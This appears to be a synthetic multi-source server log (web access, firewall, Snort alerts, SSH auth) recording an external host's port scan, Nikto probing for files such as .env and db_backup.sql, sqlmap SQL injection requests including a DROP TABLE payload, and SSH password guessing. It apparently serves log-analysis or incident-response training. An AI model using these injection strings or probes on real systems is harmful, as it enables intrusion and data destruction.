+ 192.168.1.48 - - [23/Nov/2026:10:04:59 +0000] "GET /about.html HTTP/1.1" 200 14745 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[snort_alert.log] 11/23-10:05:01.274011  [**] [1:1000001:1] ET SCAN Potential Nmap SYN Scan [**] [Classification: Attempted Information Leak] [Priority: 2] {TCP} 198.51.100.42:51030 -> 10.0.1.50:25
+ 192.168.1.22 - - [23/Nov/2026:10:05:02 +0000] "GET /assets/style.css HTTP/1.1" 200 5259 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ Nov 23 10:05:02 web-srv-01 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=198.51.100.42 DST=10.0.1.50 LEN=44 TOS=0x00 PREC=0x00 TTL=52 ID=40031 PROTO=TCP SPT=51031 DPT=53 WINDOW=1024 RES=0x00 SYN URGP=0
+ Nov 23 10:05:05 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=198.51.100.42 DST=10.0.1.50 LEN=44 TOS=0x00 PREC=0x00 TTL=52 ID=40032 PROTO=TCP SPT=51032 DPT=80 WINDOW=1024 RES=0x00 SYN URGP=0
+ 192.168.1.48 - - [23/Nov/2026:10:05:07 +0000] "GET /products HTTP/1.1" 304 10415 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[snort_alert.log] 11/23-10:05:07.208664  [**] [1:1000001:1] ET SCAN Potential Nmap SYN Scan [**] [Classification: Attempted Information Leak] [Priority: 2] {TCP} 198.51.100.42:51033 -> 10.0.1.50:110
+ Nov 23 10:05:09 web-srv-01 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=198.51.100.42 DST=10.0.1.50 LEN=44 TOS=0x00 PREC=0x00 TTL=52 ID=40034 PROTO=TCP SPT=51034 DPT=111 WINDOW=1024 RES=0x00 SYN URGP=0
+[snort_alert.log] 11/23-10:05:12.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 10.0.2.88:42199 -> 10.0.1.50:80
+ 10.0.2.14 - - [23/Nov/2026:10:05:13 +0000] "GET /profile HTTP/1.1" 304 9100 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ Nov 23 10:05:13 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.14 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=37252 PROTO=TCP SPT=59848 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.88 - - [23/Nov/2026:10:05:14 +0000] "GET /assets/app.js HTTP/1.1" 200 2769 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[auth.log] Nov 23 10:05:16 web-srv-01 sshd[1406]: Accepted publickey for bob from 192.168.1.22 port 53510 ssh2
+ Nov 23 10:05:18 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.22 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=27832 PROTO=TCP SPT=41630 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.88 - - [23/Nov/2026:10:05:27 +0000] "GET /about.html HTTP/1.1" 200 15587 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 192.168.1.15 - - [23/Nov/2026:10:05:27 +0000] "GET /images/logo.png HTTP/1.1" 200 14608 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[snort_alert.log] 11/23-10:05:30.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 10.0.2.31:57378 -> 10.0.1.50:80
+ 10.0.2.14 - - [23/Nov/2026:10:05:37 +0000] "GET /contact HTTP/1.1" 200 15159 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+[auth.log] Nov 23 10:05:38 web-srv-01 sshd[1441]: Accepted publickey for sarah from 10.0.2.14 port 57502 ssh2
+ 192.168.1.15 - - [23/Nov/2026:10:05:44 +0000] "GET /about.html HTTP/1.1" 200 6603 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ Nov 23 10:05:50 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.31 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=34867 PROTO=TCP SPT=45354 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 192.168.1.48 - - [23/Nov/2026:10:05:56 +0000] "GET /about.html HTTP/1.1" 404 4800 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[snort_alert.log] 11/23-10:06:00.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 192.168.1.15:53008 -> 10.0.1.50:80
+[snort_alert.log] 11/23-10:06:01.124772  [**] [1:2002911:5] ET WEB_SERVER Nikto Web App Scan in Progress [**] [Classification: Web Application Attack] [Priority: 2] {TCP} 198.51.100.42:52000 -> 10.0.1.50:80
+ 198.51.100.42 - - [23/Nov/2026:10:06:05 +0000] "GET /.env HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+[snort_alert.log] 11/23-10:06:07.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 10.0.2.88:53491 -> 10.0.1.50:80
+ 10.0.2.31 - - [23/Nov/2026:10:06:09 +0000] "GET /about.html HTTP/1.1" 200 9937 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ 198.51.100.42 - - [23/Nov/2026:10:06:09 +0000] "GET /backup.zip HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ 10.0.2.31 - - [23/Nov/2026:10:06:11 +0000] "GET /dashboard HTTP/1.1" 304 15651 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ Nov 23 10:06:11 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.22 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=19297 PROTO=TCP SPT=53132 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ 192.168.1.22 - - [23/Nov/2026:10:06:12 +0000] "GET /index.html HTTP/1.1" 200 17227 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 198.51.100.42 - - [23/Nov/2026:10:06:12 +0000] "GET /wp-login.php HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+[snort_alert.log] 11/23-10:06:16.485717  [**] [1:2002911:5] ET WEB_SERVER Nikto Web App Scan in Progress [**] [Classification: Web Application Attack] [Priority: 2] {TCP} 198.51.100.42:52004 -> 10.0.1.50:80
+ 198.51.100.42 - - [23/Nov/2026:10:06:20 +0000] "GET /config.php.bak HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ 10.0.2.31 - - [23/Nov/2026:10:06:24 +0000] "GET /dashboard HTTP/1.1" 200 1941 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 198.51.100.42 - - [23/Nov/2026:10:06:25 +0000] "GET /.git/config HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ 10.0.2.88 - - [23/Nov/2026:10:06:26 +0000] "GET /contact HTTP/1.1" 200 13710 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 198.51.100.42 - - [23/Nov/2026:10:06:29 +0000] "GET /server-status HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ 192.168.1.22 - - [23/Nov/2026:10:06:32 +0000] "GET /products HTTP/1.1" 200 9377 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+[snort_alert.log] 11/23-10:06:33.694267  [**] [1:2002911:5] ET WEB_SERVER Nikto Web App Scan in Progress [**] [Classification: Web Application Attack] [Priority: 2] {TCP} 198.51.100.42:52008 -> 10.0.1.50:80
+ 198.51.100.42 - - [23/Nov/2026:10:06:36 +0000] "GET /db_backup.sql HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ 198.51.100.42 - - [23/Nov/2026:10:06:41 +0000] "GET /admin HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ 192.168.1.48 - - [23/Nov/2026:10:06:43 +0000] "GET /assets/app.js HTTP/1.1" 200 4333 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 198.51.100.42 - - [23/Nov/2026:10:06:44 +0000] "GET /.env HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ Nov 23 10:06:46 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.15 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=16678 PROTO=TCP SPT=60553 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:06:47 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.88 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=24446 PROTO=TCP SPT=57856 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.31 - - [23/Nov/2026:10:06:48 +0000] "GET /assets/style.css HTTP/1.1" 200 15997 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+[snort_alert.log] 11/23-10:06:48.536923  [**] [1:2002911:5] ET WEB_SERVER Nikto Web App Scan in Progress [**] [Classification: Web Application Attack] [Priority: 2] {TCP} 198.51.100.42:52012 -> 10.0.1.50:80
+ 198.51.100.42 - - [23/Nov/2026:10:06:53 +0000] "GET /wp-login.php HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ 198.51.100.42 - - [23/Nov/2026:10:06:57 +0000] "GET /phpmyadmin/ HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ Nov 23 10:06:58 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.88 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=35938 PROTO=TCP SPT=47821 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 198.51.100.42 - - [23/Nov/2026:10:07:01 +0000] "GET /config.php.bak HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ 10.0.2.31 - - [23/Nov/2026:10:07:04 +0000] "GET /api/v1/status HTTP/1.1" 200 5085 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[snort_alert.log] 11/23-10:07:04.376327  [**] [1:2002911:5] ET WEB_SERVER Nikto Web App Scan in Progress [**] [Classification: Web Application Attack] [Priority: 2] {TCP} 198.51.100.42:52016 -> 10.0.1.50:80
+ 10.0.2.88 - - [23/Nov/2026:10:07:05 +0000] "GET /about.html HTTP/1.1" 200 5945 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 198.51.100.42 - - [23/Nov/2026:10:07:09 +0000] "GET /server-status HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ 10.0.2.31 - - [23/Nov/2026:10:07:11 +0000] "GET /index.html HTTP/1.1" 200 18127 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+[auth.log] Nov 23 10:07:12 web-srv-01 sshd[9179]: Accepted publickey for charlie from 10.0.2.31 port 46967 ssh2
+ Nov 23 10:07:12 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.22 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=17863 PROTO=TCP SPT=49484 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 198.51.100.42 - - [23/Nov/2026:10:07:13 +0000] "GET /api/debug HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ 10.0.2.31 - - [23/Nov/2026:10:07:16 +0000] "GET /assets/app.js HTTP/1.1" 304 8254 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ 10.0.2.31 - - [23/Nov/2026:10:07:17 +0000] "GET /products HTTP/1.1" 200 9549 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 198.51.100.42 - - [23/Nov/2026:10:07:17 +0000] "GET /db_backup.sql HTTP/1.1" 404 162 "-" "Mozilla/5.0 (Nikto/2.5.0)"
+ 10.0.2.14 - - [23/Nov/2026:10:07:20 +0000] "GET /api/v1/status HTTP/1.1" 200 15110 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ 198.51.100.42 - - [23/Nov/2026:10:07:20 +0000] "GET /login.php?user=admin'%20OR%201=1-- HTTP/1.1" 500 3412 "-" "sqlmap/1.7.2"
+[snort_alert.log] 11/23-10:07:25.738948  [**] [1:1000002:1] LOCAL SQL Injection Attempt Detected in URI [**] [Classification: Web Application Attack] [Priority: 1] {TCP} 198.51.100.42:52121 -> 10.0.1.50:80
+[auth.log] Nov 23 10:07:28 web-srv-01 sshd[1822]: Accepted publickey for sarah from 192.168.1.22 port 55222 ssh2
+ 198.51.100.42 - - [23/Nov/2026:10:07:28 +0000] "GET /item.php?id=1%20AND%20SLEEP(5)-- HTTP/1.1" 500 3412 "-" "sqlmap/1.7.2"
+ 192.168.1.48 - - [23/Nov/2026:10:07:29 +0000] "GET /index.html HTTP/1.1" 200 13498 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[snort_alert.log] 11/23-10:07:32.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 192.168.1.22:55669 -> 10.0.1.50:80
+[snort_alert.log] 11/23-10:07:33.914040  [**] [1:1000002:1] LOCAL SQL Injection Attempt Detected in URI [**] [Classification: Web Application Attack] [Priority: 1] {TCP} 198.51.100.42:52123 -> 10.0.1.50:80
+[auth.log] Nov 23 10:07:34 web-srv-01 sshd[1872]: Accepted publickey for alice from 10.0.2.14 port 53595 ssh2
+[auth.log] Nov 23 10:07:35 web-srv-01 sshd[6000]: Accepted publickey for dev_ops from 192.168.1.22 port 51457 ssh2
+ 198.51.100.42 - - [23/Nov/2026:10:07:36 +0000] "GET /login.php?user=deploy'%20OR%20'1'='1 HTTP/1.1" 500 3412 "-" "sqlmap/1.7.2"
+ 192.168.1.15 - - [23/Nov/2026:10:07:40 +0000] "GET /images/logo.png HTTP/1.1" 200 7466 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 192.168.1.22 - - [23/Nov/2026:10:07:40 +0000] "GET /index.html HTTP/1.1" 200 15819 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[snort_alert.log] 11/23-10:07:41.874320  [**] [1:1000002:1] LOCAL SQL Injection Attempt Detected in URI [**] [Classification: Web Application Attack] [Priority: 1] {TCP} 198.51.100.42:52125 -> 10.0.1.50:80
+ 198.51.100.42 - - [23/Nov/2026:10:07:45 +0000] "GET /login.php?user=admin'%20UNION%20SELECT%201,version(),database()-- HTTP/1.1" 500 3412 "-" "sqlmap/1.7.2"
+ 192.168.1.22 - - [23/Nov/2026:10:07:46 +0000] "GET /api/v1/status HTTP/1.1" 200 9379 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[snort_alert.log] 11/23-10:07:48.234632  [**] [1:1000002:1] LOCAL SQL Injection Attempt Detected in URI [**] [Classification: Web Application Attack] [Priority: 1] {TCP} 198.51.100.42:52127 -> 10.0.1.50:80
+[auth.log] Nov 23 10:07:49 web-srv-01 sshd[2084]: Accepted publickey for dev_ops from 192.168.1.15 port 48773 ssh2
+[auth.log] Nov 23 10:07:51 web-srv-01 sshd[4115]: Accepted publickey for bob from 10.0.2.31 port 60860 ssh2
+ Nov 23 10:07:52 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.15 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=58685 PROTO=TCP SPT=50339 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ 198.51.100.42 - - [23/Nov/2026:10:07:53 +0000] "GET /search.php?q=';DROP%20TABLE%20users;-- HTTP/1.1" 500 3412 "-" "sqlmap/1.7.2"
+[snort_alert.log] 11/23-10:07:56.957842  [**] [1:1000002:1] LOCAL SQL Injection Attempt Detected in URI [**] [Classification: Web Application Attack] [Priority: 1] {TCP} 198.51.100.42:52129 -> 10.0.1.50:80
+ Nov 23 10:07:58 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.48 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=37861 PROTO=TCP SPT=60481 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.14 - - [23/Nov/2026:10:07:58 +0000] "GET /profile HTTP/1.1" 200 7503 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 198.51.100.42 - - [23/Nov/2026:10:08:00 +0000] "GET /login.php?user=admin'%20OR%201=1-- HTTP/1.1" 500 3412 "-" "sqlmap/1.7.2"
+ 10.0.2.14 - - [23/Nov/2026:10:08:01 +0000] "GET /images/logo.png HTTP/1.1" 200 1552 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ Nov 23 10:08:03 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.15 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=20467 PROTO=TCP SPT=55250 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+[snort_alert.log] 11/23-10:08:05.208803  [**] [1:1000002:1] LOCAL SQL Injection Attempt Detected in URI [**] [Classification: Web Application Attack] [Priority: 1] {TCP} 198.51.100.42:52131 -> 10.0.1.50:80
+ 198.51.100.42 - - [23/Nov/2026:10:08:08 +0000] "GET /item.php?id=1%20AND%20SLEEP(5)-- HTTP/1.1" 500 3412 "-" "sqlmap/1.7.2"
+ 192.168.1.15 - - [23/Nov/2026:10:08:10 +0000] "GET /images/logo.png HTTP/1.1" 304 3056 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[snort_alert.log] 11/23-10:08:13.830253  [**] [1:1000002:1] LOCAL SQL Injection Attempt Detected in URI [**] [Classification: Web Application Attack] [Priority: 1] {TCP} 198.51.100.42:52133 -> 10.0.1.50:80
+ 10.0.2.88 - - [23/Nov/2026:10:08:14 +0000] "GET /profile HTTP/1.1" 200 15850 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 10.0.2.14 - - [23/Nov/2026:10:08:15 +0000] "GET /dashboard HTTP/1.1" 200 3422 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ Nov 23 10:08:16 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.15 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=22503 PROTO=TCP SPT=62954 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ 198.51.100.42 - - [23/Nov/2026:10:08:17 +0000] "GET /login.php?user=deploy'%20OR%20'1'='1 HTTP/1.1" 200 3412 "-" "sqlmap/1.7.2"
+ Nov 23 10:08:18 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.22 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=46320 PROTO=TCP SPT=46724 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:08:19 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.14 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=49280 PROTO=TCP SPT=52569 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+[auth.log] Nov 23 10:08:26 web-srv-01 sshd[4908]: Accepted publickey for sarah from 192.168.1.22 port 44993 ssh2
+ Nov 23 10:08:26 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.88 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=44614 PROTO=TCP SPT=42682 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.14 - - [23/Nov/2026:10:08:26 +0000] "GET /assets/style.css HTTP/1.1" 200 3947 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 192.168.1.48 - - [23/Nov/2026:10:08:28 +0000] "GET /about.html HTTP/1.1" 200 1518 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ 192.168.1.15 - - [23/Nov/2026:10:08:31 +0000] "GET /profile HTTP/1.1" 200 17963 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ Nov 23 10:08:33 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.88 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=51172 PROTO=TCP SPT=61600 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ 192.168.1.22 - - [23/Nov/2026:10:08:33 +0000] "GET /index.html HTTP/1.1" 200 11988 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[auth.log] Nov 23 10:08:34 web-srv-01 sshd[2876]: Accepted publickey for alice from 10.0.2.31 port 62291 ssh2
+ 10.0.2.14 - - [23/Nov/2026:10:08:37 +0000] "GET /about.html HTTP/1.1" 200 2677 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 192.168.1.48 - - [23/Nov/2026:10:08:44 +0000] "GET /images/logo.png HTTP/1.1" 304 4003 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[auth.log] Nov 23 10:08:44 web-srv-01 sshd[9647]: Accepted publickey for sarah from 192.168.1.22 port 63830 ssh2
+ 10.0.2.88 - - [23/Nov/2026:10:08:45 +0000] "GET /api/v1/status HTTP/1.1" 200 9134 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 10.0.2.88 - - [23/Nov/2026:10:08:46 +0000] "GET /assets/app.js HTTP/1.1" 200 6579 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 10.0.2.88 - - [23/Nov/2026:10:08:53 +0000] "GET /images/logo.png HTTP/1.1" 200 16345 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[snort_alert.log] 11/23-10:09:00.000000  [**] [1:2001219:19] ET SCAN Potential SSH Scan / Brute Force [**] [Classification: Attempted Information Leak] [Priority: 2] {TCP} 198.51.100.42:53000 -> 10.0.1.50:22
+[auth.log] Nov 23 10:09:04 web-srv-01 sshd[8412]: Failed password for invalid user admin from 198.51.100.42 port 53001 ssh2
+ 10.0.2.31 - - [23/Nov/2026:10:09:06 +0000] "GET /assets/style.css HTTP/1.1" 200 16133 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 192.168.1.15 - - [23/Nov/2026:10:09:07 +0000] "GET /assets/style.css HTTP/1.1" 304 11752 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[auth.log] Nov 23 10:09:08 web-srv-01 sshd[8412]: Failed password for ubuntu from 198.51.100.42 port 53002 ssh2
+ 10.0.2.31 - - [23/Nov/2026:10:09:11 +0000] "GET /products HTTP/1.1" 200 14740 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ Nov 23 10:09:12 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.88 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=13665 PROTO=TCP SPT=47196 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+[auth.log] Nov 23 10:09:12 web-srv-01 sshd[8412]: Failed password for invalid user test from 198.51.100.42 port 53003 ssh2
+ 192.168.1.48 - - [23/Nov/2026:10:09:16 +0000] "GET /profile HTTP/1.1" 200 5192 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 192.168.1.22 - - [23/Nov/2026:10:09:16 +0000] "GET /images/logo.png HTTP/1.1" 200 1913 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[auth.log] Nov 23 10:09:16 web-srv-01 sshd[8412]: Failed password for invalid user guest from 198.51.100.42 port 53004 ssh2
+[auth.log] Nov 23 10:09:20 web-srv-01 sshd[8412]: Failed password for invalid user oracle from 198.51.100.42 port 53005 ssh2
+[snort_alert.log] 11/23-10:09:24.000000  [**] [1:2001219:19] ET SCAN Potential SSH Scan / Brute Force [**] [Classification: Attempted Information Leak] [Priority: 2] {TCP} 198.51.100.42:53006 -> 10.0.1.50:22
+[snort_alert.log] 11/23-10:09:25.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 192.168.1.22:54900 -> 10.0.1.50:80
+ 192.168.1.15 - - [23/Nov/2026:10:09:26 +0000] "GET /products HTTP/1.1" 200 8833 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[auth.log] Nov 23 10:09:28 web-srv-01 sshd[8412]: Failed password for www-data from 198.51.100.42 port 53007 ssh2
+ Nov 23 10:09:31 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.48 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=11808 PROTO=TCP SPT=53096 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.14 - - [23/Nov/2026:10:09:31 +0000] "GET /dashboard HTTP/1.1" 200 12668 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ 10.0.2.31 - - [23/Nov/2026:10:09:31 +0000] "GET /assets/style.css HTTP/1.1" 200 7042 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[auth.log] Nov 23 10:09:32 web-srv-01 sshd[8412]: Failed password for deploy from 198.51.100.42 port 53008 ssh2
+[auth.log] Nov 23 10:09:36 web-srv-01 sshd[8412]: Failed password for root from 198.51.100.42 port 53009 ssh2
+ 10.0.2.31 - - [23/Nov/2026:10:09:37 +0000] "GET /assets/app.js HTTP/1.1" 200 8900 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[auth.log] Nov 23 10:09:40 web-srv-01 sshd[8412]: Failed password for invalid user admin from 198.51.100.42 port 53010 ssh2
+ 192.168.1.22 - - [23/Nov/2026:10:09:43 +0000] "GET /profile HTTP/1.1" 200 17582 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[auth.log] Nov 23 10:09:44 web-srv-01 sshd[8412]: Failed password for ubuntu from 198.51.100.42 port 53011 ssh2
+[snort_alert.log] 11/23-10:09:48.000000  [**] [1:2001219:19] ET SCAN Potential SSH Scan / Brute Force [**] [Classification: Attempted Information Leak] [Priority: 2] {TCP} 198.51.100.42:53012 -> 10.0.1.50:22
+[auth.log] Nov 23 10:09:52 web-srv-01 sshd[8412]: Failed password for invalid user guest from 198.51.100.42 port 53013 ssh2
+[auth.log] Nov 23 10:09:54 web-srv-01 sshd[3616]: Accepted publickey for dev_ops from 10.0.2.14 port 48135 ssh2
+[auth.log] Nov 23 10:09:56 web-srv-01 sshd[8412]: Failed password for invalid user oracle from 198.51.100.42 port 53014 ssh2
